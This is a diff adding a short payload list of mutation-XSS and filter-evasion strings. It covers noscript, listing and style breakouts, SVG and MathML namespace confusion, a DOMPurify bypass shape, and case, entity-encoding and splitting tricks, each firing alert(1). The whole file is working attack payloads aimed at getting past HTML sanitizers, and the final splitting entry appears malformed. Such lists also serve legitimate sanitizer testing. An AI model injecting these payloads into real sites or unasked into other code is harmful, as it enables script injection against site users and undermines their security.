@@ -1,0 +1,17 @@
+# Mutation XSS (mXSS) & filter-evasion — payloads that mutate into live script after the browser/ sanitizer "fixes" the HTML.
+# --- Classic mXSS via innerHTML re-parsing (bypasses many sanitizers) ---
+<listing>&lt;img src=1 onerror=alert(1)&gt;</listing>
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<svg></p><style><a id="</style><img src=1 onerror=alert(1)>">
+# --- SVG/MathML namespace confusion ---
+<svg><style><img src=x onerror=alert(1)></style></svg>
+<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>
+# --- DOMPurify-era bypass shapes (test current version) ---
+<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>
+# --- Attribute/case/encoding evasion ---
+<img src=x OnErRoR=alert(1)>
+<img/src="x"/onerror=alert(1)>
+<img src=x onerror=&#97;lert(1)>
+<a href="javas&#99;ript:alert(1)">x</a>
+# --- Null/whitespace splitting ---
+<img src=x onerror="ale"+"rt(1)">
